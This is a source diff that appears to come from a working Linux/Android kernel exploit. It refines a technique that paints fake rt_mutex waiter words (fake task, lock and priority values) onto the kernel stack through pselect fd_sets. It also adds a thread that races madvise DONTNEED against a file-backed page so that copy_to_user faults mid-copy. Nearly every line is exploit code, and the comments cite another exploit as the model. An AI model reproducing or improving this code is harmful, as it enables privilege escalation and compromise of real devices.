@@ -130,19 +130,16 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
     uint64_t value;
     const char *name;
   } words[] = {
-    {0, SLIDE_LOGGERS_0_1, "tree_pc"},
+    {0, 1, "tree_parent_color"},
     {1, 0, "tree_right"},
-    {2, SLIDE_RANDOM_BOOT_ID_DATA, "tree_left"},
-    {3, FAKE_WAITER_PRIO, "tree_prio"},
-    {5, SLIDE_LOGGERS_0_1, "pi0"},
-    {6, 0, "pi1"},
-    {7, SLIDE_RANDOM_BOOT_ID_DATA, "pi2"},
-    {8, FAKE_WAITER_PRIO, "pi_prio"},
-    {9, 0, "pi_deadline"},
-    {10, SLIDE_INIT_TASK, "task"},
-    {11, fake_lock, "lock"},
-    {12, 3, "wake_state"},
-    {13, 0, "ww_ctx"},
+    {2, 0, "tree_left"},
+    {3, SLIDE_LOGGERS_0_1, "pi_parent_color"},
+    {4, 0, "pi_right"},
+    {5, SLIDE_RANDOM_BOOT_ID_DATA, "pi_left"},
+    {6, SLIDE_INIT_TASK, "task"},
+    {7, fake_lock, "lock"},
+    {8, FAKE_WAITER_PRIO, "prio"},
+    {9, 0, "deadline"},
   };
   for (size_t i = 0; i < sizeof(words) / sizeof(words[0]); i++) {
     struct slide_waiter_word *w = &words[i];
@@ -161,6 +158,24 @@ void open_slide_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int read_fd) {
   FD_SET(SLIDE_PSELECT_NFDS - 1, ex);
 }
 
+struct slide_stall_pack {
+  void *page;
+  size_t size;
+};
+
+static void *slide_dontneed_out_page(void *arg) {
+  struct slide_stall_pack *p = (struct slide_stall_pack *)arg;
+  // Race: drop OUT file-backed page so kernel copy_to_user faults while
+  // waiter is still painted on stack (like Wtrwx fops.c:2113 t878u_dontneed_out_page).
+  for (int i = 0; i < 2000; i++) {
+    (void)madvise(p->page, p->size, MADV_DONTNEED);
+    if ((i & 15) == 0) {
+      usleep(1);
+    }
+  }
+  return NULL;
+}
+
 void slide_pselect_stack_copy(void) {
   if (!page_base || !fake_lock || !fake_w0) {
     pr_error("slide pselect missing kernel page base=%016zx lock=%016zx w0=%016zx\n",
@@ -168,8 +183,11 @@ void slide_pselect_stack_copy(void) {
     return;
   }
 
-  // MUNCH res-race: out is a file-backed page so madvise DONTNEED can stall it.
-  // Keep SLIDE shift 15 (words 21/22/23 -> res_out[1/2/3]) like fops.c out[1/2/3].
+  // MUNCH res-race: out is file-backed mmap so global 15..29 (res_in/res_out/res_ex)
+  // land in file-backed area that can be raced with madvise DONTNEED (like
+  // Wtrwx fops.c:2140-2200). Keep SLIDE_PSELECT_WORD_SHIFT 15 (words 21/22/23 ->
+  // res_out[1/2/3]) like fops.c out[1/2/3]. With words_per_set=5, waiter 0..9 at
+  // global 15..24: 15..19=res_in, 20..24=res_out (task@21 lock@22 prio@23 = res_out[1/2/3]).
   size_t page_size = 4096;
   const char *stall_path = "/data/local/tmp/ionstack_out.page";
   int stall_fd = open(stall_path, O_RDWR | O_CREAT | O_CLOEXEC, 0600);
@@ -201,6 +219,10 @@ void slide_pselect_stack_copy(void) {
     }
     close(pipefd[0]);
     close(pipefd[1]);
+    if (out_page != MAP_FAILED) {
+      munmap(out_page, page_size);
+      close(stall_fd);
+    }
     return;
   }
 
@@ -210,8 +232,10 @@ void slide_pselect_stack_copy(void) {
   fd_set *out = out_page != MAP_FAILED ? (fd_set *)out_page : &stack_out;
   if (out_page != MAP_FAILED) {
     memset(out_page, 0, page_size);
+  } else {
     FD_ZERO(&stack_out);
   }
+  // prepare paints waiter words 0..9 at global 15..24 -> res_out[1/2/3] for task/lock/prio
   prepare_slide_pselect_fdsets(&in, out, &ex);
   open_slide_selected_fds(&in, out, &ex, high_read);
   if (out_page != MAP_FAILED) {
@@ -237,8 +261,20 @@ void slide_pselect_stack_copy(void) {
   atomic_store(&slide_consume_go, 1);
   errno = 0;
 
-  int ret = pselect(SLIDE_PSELECT_NFDS, &in, &out, &ex, timeoutp, NULL);
+  // Start madvise stall thread if we have file-backed out page (like Wtrwx fops.c t878u_dontneed_out_page)
+  struct slide_stall_pack pack = {.page = out_page, .size = page_size};
+  pthread_t staller_thr;
+  int thr_ok = 0;
+  if (out_page != MAP_FAILED) {
+    thr_ok = pthread_create(&staller_thr, NULL, slide_dontneed_out_page, &pack) == 0;
+  }
+  pr_info("slide pselect entering nfds=%d out_page=%p thr=%d\n", SLIDE_PSELECT_NFDS, out_page, thr_ok);
+
+  int ret = pselect(SLIDE_PSELECT_NFDS, &in, out, &ex, timeoutp, NULL);
   int saved_errno = errno;
+  if (thr_ok) {
+    pthread_join(staller_thr, NULL);
+  }
   atomic_store(&slide_consume_go, 0);
   pr_info("slide pselect returned ret=%d errno=%d calls=%d sched_ok=%d "
           "last_sched_ret=%d last_sched_errno=%d\n",
